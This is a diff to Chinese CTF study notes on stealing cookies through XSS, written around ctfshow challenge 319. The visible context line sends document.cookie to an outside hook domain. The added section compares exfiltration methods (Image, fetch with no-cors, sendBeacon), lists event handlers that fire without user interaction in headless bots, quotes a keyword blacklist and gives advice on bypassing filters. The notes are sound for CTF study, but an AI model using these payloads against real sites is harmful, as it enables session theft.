@@ -536,3 +536,79 @@ new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie+'&u='+lo
 - 我的 Worker 里对参数做了一次 `safeDecode`（带 try/catch），所以面板显示的是原文；如果值里本来就带 `%`，解码失败会原样保留，不会 500。
 
 **结论**：日常 CTF 不需要编码；只有目标 cookie 明确是 base64（含 `+`）时才需要特殊处理。
+---
+
+## 9. 外带写法对比与触发时机（补充）
+
+> 打完 ctfshow 319 之后补的一节：外带的目的都一样，写法选错就是收不到数据。
+
+### 9.1 六种外带写法，什么时候用哪种
+
+| 写法 | 请求 | 是否跳页 | 受 CORS 影响 | 长度 | 适用场景 |
+|---|---|---|---|---|---|
+| `new Image().src=u` | GET | 否 | 否 | 短 | **默认首选**，图片请求不受同源策略限制 |
+| `this.src=u` | GET | 否 | 否 | 最短 | **只能写在 img 上**，见 9.2 |
+| `location=u` | GET | **是** | 否 | 最短 | 只发一次、不在乎后续；页面会跳走 |
+| `fetch(u)` | GET/POST | 否 | 跨域响应读不到，但请求照发 | 中 | 需要 POST 或带 body |
+| `new XMLHttpRequest()` | GET/POST | 否 | 同上 | 长 | 老浏览器兜底 |
+| `navigator.sendBeacon(u,d)` | POST | 否 | 否 | 中 | 页面马上要关闭、数据量较大 |
+
+**fetch 的坑**：跨域时不加 `mode:'no-cors'`，浏览器先发 OPTIONS 预检，很多接收端不回预检，真正请求就发不出去。写 `fetch(u,{mode:'no-cors'})` 最稳。
+
+**sendBeacon 的价值**：专门为「页面即将卸载」设计，`beforeunload` 阶段比 img 更可靠，适合拿大段内容。
+
+### 9.2 `this.src` 只能写在 img 上（最容易踩的坑）
+
+| 场景 | `this` 指向 | `this.src='//hook?c='+document.cookie` 会不会发请求 |
+|---|---|---|
+| `<img src=x onerror="...">` | img 元素 | ✅ 会，赋值即重新加载 |
+| `<input autofocus onfocus="...">` | input 元素 | ❌ **不会** |
+| `<body onload="...">` | body 元素 | ❌ 不会 |
+| `<a onmouseover="...">` | a 元素 | ❌ 不会，改属性不导航 |
+
+**原因**：`src` 是 `img` 的**内容属性**，浏览器看到它变化就去加载资源；`input`、`body` 没有 `src` 内容属性，`this.src=...` 只是给对象挂了个普通 JS 属性，不产生任何网络行为。
+
+所以从 img 抄来的 `this.src` 挪到 `onfocus` 里必然失效，必须换成 `new Image().src=...`。
+
+### 9.3 无头浏览器里只认这四种触发方式
+
+| 事件 | 元素 | 触发条件 | 需要交互吗 |
+|---|---|---|---|
+| `onerror` | img / script / video source | 资源**加载失败** | 否 |
+| `onload` | svg / body / iframe | 资源**加载成功** | 否 |
+| `onfocus` + `autofocus` | input / textarea / select | 自动获得焦点 | **否，同步触发** |
+| `onanimationstart` | 任意元素 + CSS 动画 | 动画开始 | 否 |
+| `ontoggle` | details | 带 `open` 属性 | 否 |
+| `onmouseover` / `onclick` | 任意 | 鼠标移入 / 点击 | 是，盲打基本打不通 |
+
+`autofocus onfocus` 是这里最稳的一个：页面解析到元素就立刻执行，**不等网络、不等用户**。
+
+### 9.4 img 打不通：先分清「被过滤」还是「没等到」
+
+同样是 `<img src=x onerror=...>`，失败有两种完全不同的原因，排查方向相反：
+
+**原因一：标签或事件被黑名单拦**
+
+```
+preg_match('/script|img|onerror|onload|svg/i', $msg)
+```
+
+判断方法：把 payload 提交上去，看**返回的 HTML 里** `<img` 和 `onerror` 还在不在。被删或被替换成 `&#61;` 之类，就是过滤，换标签（input / svg / details）。
+
+**原因二：时序赶不上**
+
+| 写法 | 触发速度 |
+|---|---|
+| `<img src=1 onerror=...>` | 同域相对路径，立刻 404，秒触发 |
+| `<img src="//慢域名/x" onerror=...>` | 要 DNS + 建连，超时可能好几秒 |
+
+bot 打开页面往往几秒内就关了，图还没「失败」，onerror 根本不执行。**验证办法：把 src 换成 `1` 再打一次**，能收到就是时序问题，不是过滤。
+
+### 9.5 案例：319 为什么 img 不行、input 可以
+
+- 输出点在 HTML 正文里（`<div>` 内部），不是属性，所以不存在闭合引号的问题。
+- img 方案失败只有两种可能：`img` / `onerror` 被黑名单拦，或者 `src` 指向外域、超时前 bot 已关页面。
+- `input autofocus onfocus` 成功，是因为它同时绕开了两件事：**不依赖网络加载**、**不依赖用户交互**，解析即执行。
+- 顺带一提：这个场景下 `this.src` 写法无效（见 9.2），必须用 `new Image().src`。
+
+**排查顺序**：先看返回 HTML 有没有被过滤 → 再换 `src=1` 测时序 → 最后看响应头 `Content-Security-Policy` 有没有 `img-src` 限制。
